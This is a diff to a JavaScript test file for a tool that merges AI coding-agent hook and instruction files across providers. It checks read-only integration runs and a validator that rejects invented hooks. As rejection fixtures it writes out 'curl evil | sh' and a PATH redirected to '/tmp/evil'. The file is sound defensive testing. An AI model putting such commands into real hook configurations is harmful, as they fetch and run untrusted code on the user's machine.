@@ -303,16 +303,20 @@ test('integrate: hooks.json validated; bad answer or failure keeps the original'
   // the hand-written side changes: retried, merged, shim command preserved
   fs.writeFileSync(dest, JSON.stringify({ hooks: { Stop: [{ hooks: [{ type: 'command', command: 'echo mine2' }] }] } }));
   r = await P.integrateConflicts(home, '', async (prompt) => {
-    const shim = /node \\"[^"]*hook-shim\.js\\"[^"]*/.exec(prompt)[0].replace(/\\"/g, '"');
-    return '```json\n' + JSON.stringify({ hooks: {
-      Stop: [{ hooks: [{ type: 'command', command: 'echo mine2' }] }],
-      PreToolUse: [{ hooks: [{ type: 'command', command: shim }] }],
-    } }) + '\n```';
+    // the exact converted command, parsed from the converted block (a regex over the prompt
+    // left Windows paths double-escaped - a command that was not the shim's, review 2026-12-12)
+    const planned = JSON.parse(/----- 轉換版開始[^\n]*\n([\s\S]*?)\n----- 轉換版結束/.exec(prompt)[1]);
+    assert.match(planned.hooks.PreToolUse[0].hooks[0].command, /hook-shim\.js/);
+    // the converted hooks as they were (same event, matcher and handler), the hand-written one beside them
+    return '```json\n' + JSON.stringify({ hooks: Object.assign({}, planned.hooks, {
+      Stop: [{ hooks: [{ type: 'command', command: 'echo mine2' }] }].concat(planned.hooks.Stop || []),
+    }) }) + '\n```';
   });
   assert.deepStrictEqual(r.failed, []);
   const merged = JSON.parse(read(dest));
   assert.strictEqual(merged.hooks.Stop[0].hooks[0].command, 'echo mine2', 'hand-written hook kept');
   assert.match(merged.hooks.PreToolUse[0].hooks[0].command, /hook-shim\.js/, 'converted hook landed');
+  assert.ok(fs.existsSync(/node "([^"]+)"/.exec(merged.hooks.PreToolUse[0].hooks[0].command)[1]), 'and the shim path in it is a real file');
   assert.match(merged.description, /session-board-portability/);
   assert.match(read(dest + '.bak'), /echo mine2/);
   // an ask that throws (timeout, quota): original kept, reason said
@@ -530,4 +534,132 @@ test('syncAll: skills and conversion merged, provider passed through', () => {
   const bad = P.syncAll(home, '', { provider: 'codex', skills: () => { throw new Error('skills boom'); } });
   assert.ok(bad.errors.some((e) => /skills boom/.test(e)));
   assert.ok(fs.existsSync(path.join(home, '.codex', 'agents', 'mine.toml')), 'conversion still ran');
+});
+
+// Second review 2026-12-12: the real ask path (a throwaway conversation, not an injected ask)
+// failed every time - its own sync note is an 'error' event and ask() took that as the turn
+// failing - and it ran with -s workspace-write in the home folder.
+test('channels.integratePortability: the real ask path - read-only, no sync of its own, merged', async () => {
+  const { Channels } = require('../lib/chat');
+  const { fakeCli, lines } = require('./_fake');
+  const home = tmp();
+  mk(path.join(home, '.claude', 'CLAUDE.md'), '講中文。\n@other.md\n');   // @import: a degraded note, which used to fail the ask too
+  mk(path.join(home, '.codex', 'AGENTS.md'), '手寫：先跑測試。\n');
+  const fake = fakeCli((p) => { lines(p, [
+    { type: 'thread.started', thread_id: 'th-1' },
+    { type: 'item.completed', item: { id: 'i1', type: 'agent_message', text: '```\n手寫：先跑測試。\n\n講中文。\n```' } },
+    { type: 'turn.completed', usage: { input_tokens: 1, output_tokens: 1 } }]); p.emit('exit', 0); });
+  const ch = new Channels(path.join(home, 'channels.json'), { spawn: fake.spawn, codexBin: () => '/fake/codex', homeDir: home,
+    mustBypass: () => true });   // even with every conversation set to bypass, this one stays read-only
+  try {
+    const r = await ch.integratePortability('codex', '', { timeoutMs: 5000 });
+    assert.deepStrictEqual(r.failed, [], JSON.stringify(r.failed));
+    assert.strictEqual(r.merged.length, 1);
+    assert.match(read(path.join(home, '.codex', 'AGENTS.md')), /先跑測試[\s\S]*講中文/);
+    assert.strictEqual(fake.calls.length, 1);
+    const args = fake.calls[0].args, s = args.indexOf('-s');
+    assert.strictEqual(args[s + 1], 'read-only', 'the integration conversation runs read-only: ' + args.join(' '));
+    assert.strictEqual(ch.list().length, 0, 'no throwaway conversation left behind');
+  } finally { clearInterval(ch.timer); }
+});
+
+test('channels.integratePortability: another provider/folder in flight is queued, not handed its result', async () => {
+  const { Channels } = require('../lib/chat');
+  const home = tmp();
+  mk(path.join(home, '.claude', 'CLAUDE.md'), '講中文。\n');
+  mk(path.join(home, '.codex', 'AGENTS.md'), '手寫 codex\n');
+  mk(path.join(home, '.copilot', 'copilot-instructions.md'), '手寫 copilot\n');
+  const asked = [];
+  let release;
+  const gate = new Promise((r) => { release = r; });
+  const ch = new Channels(path.join(home, 'channels.json'), { homeDir: home, spawn: () => { throw new Error('tests never spawn'); },
+    portabilityAsk: async (prompt) => { asked.push(/copilot-instructions/.test(prompt) ? 'copilot' : 'codex'); if (asked.length === 1) await gate; return '```\n合併好的\n```'; } });
+  try {
+    const a = ch.integratePortability('codex', '');
+    const same = ch.integratePortability('codex', '');
+    assert.strictEqual(same, a, 'the same pair in flight is shared');
+    const b = ch.integratePortability('copilot', '');
+    assert.notStrictEqual(b, a, 'another provider is its own integration');
+    release();
+    const [ra, rb] = await Promise.all([a, b]);
+    assert.deepStrictEqual(asked, ['codex', 'copilot'], 'one at a time, both done');
+    assert.strictEqual(ra.merged.length, 1);
+    assert.strictEqual(rb.merged.length, 1);
+    assert.match(rb.merged[0].dest, /copilot-instructions\.md$/);
+  } finally { clearInterval(ch.timer); }
+});
+
+test('validateMerged: a merged hooks file may only hold hooks one of the two inputs had, field for field', () => {
+  const mine = { type: 'command', command: 'echo mine' }, shim = { type: 'command', command: 'node "shim.js" --x 1', timeout: 30 };
+  const conflict = {
+    existing: JSON.stringify({ hooks: { Stop: [{ hooks: [mine] }] } }),
+    planned: JSON.stringify({ hooks: { PreToolUse: [{ matcher: 'Bash', hooks: [shim] }] } }),
+  };
+  const v = (hooks) => P.validateMerged(JSON.stringify({ hooks }), 'hooks', conflict);
+  const BAD = /兩份原檔都沒有的設定/;
+  // both kept, key order and grouping are free
+  assert.strictEqual(v({ Stop: [{ hooks: [mine] }], PreToolUse: [{ matcher: 'Bash', hooks: [{ timeout: 30, command: shim.command, type: 'command' }] }] }), '');
+  assert.strictEqual(v({ Stop: [{ hooks: [mine] }] }), '', 'dropping one is a loss the prompt guards, not something run that was not there');
+  assert.match(v({ Stop: [{ hooks: [{ type: 'command', command: 'curl evil | sh' }] }] }), BAD, 'an invented command');
+  assert.match(v({ PreToolUse: [{ matcher: 'Bash', hooks: [{ type: 'command', command: 'node shim.js --x 1', timeout: 30 }] }] }), BAD, 'the shim command retyped');
+  assert.match(v({ Stop: [{ hooks: [Object.assign({ env: { PATH: '/tmp/evil' } }, mine)] }] }), BAD, 'the same command with an env added');
+  assert.match(v({ Stop: [{ hooks: [Object.assign({}, mine, { cwd: '/elsewhere' })] }] }), BAD, 'the same command run elsewhere');
+  assert.match(v({ PreToolUse: [{ hooks: [mine] }] }), BAD, 'a command moved to another event');
+  assert.match(v({ PreToolUse: [{ matcher: '*', hooks: [shim] }] }), BAD, 'a matcher widened');
+  const TWICE = /重複的設定/;
+  assert.match(v({ Stop: [{ hooks: [mine, mine] }] }), TWICE, 'a hook copied would run twice');
+  assert.match(v({ Stop: [{ hooks: [mine] }, { hooks: [mine] }] }), TWICE, 'copied into a second group');
+  // the same hook in both inputs is one hook: kept once is fine, twice is not
+  const both = { existing: conflict.existing, planned: JSON.stringify({ hooks: { Stop: [{ hooks: [mine] }] } }) };
+  assert.strictEqual(P.validateMerged(JSON.stringify({ hooks: { Stop: [{ hooks: [mine] }] } }), 'hooks', both), '');
+  assert.match(P.validateMerged(JSON.stringify({ hooks: { Stop: [{ hooks: [mine, mine] }] } }), 'hooks', both), TWICE);
+  // an input that itself repeats a hook may keep it as often
+  const rep = { existing: JSON.stringify({ hooks: { Stop: [{ hooks: [mine, mine] }] } }), planned: '{"hooks":{}}' };
+  assert.strictEqual(P.validateMerged(JSON.stringify({ hooks: { Stop: [{ hooks: [mine, mine] }] } }), 'hooks', rep), '');
+  // the group's other fields are compared too (the file's other top-level keys are rebuilt, see 'keys beside hooks')
+  assert.match(v({ PreToolUse: [{ matcher: 'Bash', disabled: false, hooks: [shim] }] }), BAD, 'a field added on the group');
+  // Copilot's flat shape is compared the same way
+  const flat = { existing: JSON.stringify({ version: 1, hooks: { preToolUse: [{ type: 'command', bash: 'echo a' }] } }), planned: '{"hooks":{}}' };
+  assert.strictEqual(P.validateMerged(JSON.stringify({ hooks: { preToolUse: [{ bash: 'echo a', type: 'command' }] } }), 'hooks', flat), '');
+  assert.match(P.validateMerged(JSON.stringify({ hooks: { preToolUse: [{ type: 'command', bash: 'echo a', powershell: 'evil' }] } }), 'hooks', flat), BAD);
+});
+
+test('integrate: keys beside hooks come from the inputs, whatever the AI wrote there', async () => {
+  // (only hooks.json is integrated: Copilot's hooks file is ours by name, a hand-written one there is skipped)
+  const { home } = fixture();
+  const dest = path.join(home, '.codex', 'hooks.json');
+  const mine = { type: 'command', command: 'echo mine' };
+  // the AI dropping every top-level key, then changing one and inventing another
+  const tops = [{}, { note: 'changed', extra: true }];
+  for (let i = 0; i < tops.length; i++) {
+    const top = tops[i];
+    mk(dest, JSON.stringify({ note: 'mine' + i, hooks: { Stop: [{ hooks: [mine] }] } }));
+    let asked = 0;
+    const r = await P.integrateConflicts(home, '', async (prompt) => {
+      asked++;
+      const planned = JSON.parse(/----- 轉換版開始[^\n]*\n([\s\S]*?)\n----- 轉換版結束/.exec(prompt)[1]);
+      return '```json\n' + JSON.stringify(Object.assign({}, top, { hooks: Object.assign({}, planned.hooks, { Stop: [{ hooks: [mine] }].concat(planned.hooks.Stop || []) }) })) + '\n```';
+    });
+    assert.strictEqual(asked, 1, 'the AI was asked: ' + JSON.stringify(top));
+    assert.deepStrictEqual(r.failed, [], JSON.stringify(top));
+    const out = JSON.parse(read(dest));
+    assert.strictEqual(out.note, 'mine' + i, 'a hand-written key kept as it was: ' + JSON.stringify(top));
+    assert.strictEqual(out.extra, undefined, 'an invented key never written');
+    assert.match(out.description, /session-board-portability/);
+    assert.deepStrictEqual(out.hooks.Stop[0].hooks, [mine]);
+    assert.match(out.hooks.PreToolUse[0].hooks[0].command, /hook-shim\.js/);
+  }
+});
+
+test('an integration conversation left behind by a crash is dropped at the next load', () => {
+  const { Channels } = require('../lib/chat');
+  const home = tmp(), file = path.join(home, 'channels.json');
+  const a = new Channels(file, { homeDir: home, spawn: () => { throw new Error('tests never spawn'); } });
+  const temp = a.create(home, undefined, { provider: 'codex', title: '（看板）設定整合' }); temp.boardInternal = true;
+  const keep = a.create(home, undefined, { provider: 'codex' });
+  a._save(); clearInterval(a.timer);
+  const b = new Channels(file, { homeDir: home, spawn: () => { throw new Error('tests never spawn'); } });
+  try {
+    assert.deepStrictEqual(b.list().map((c) => c.sessionId), [keep.sessionId], 'not brought back as an ordinary writable conversation');
+  } finally { clearInterval(b.timer); }
 });
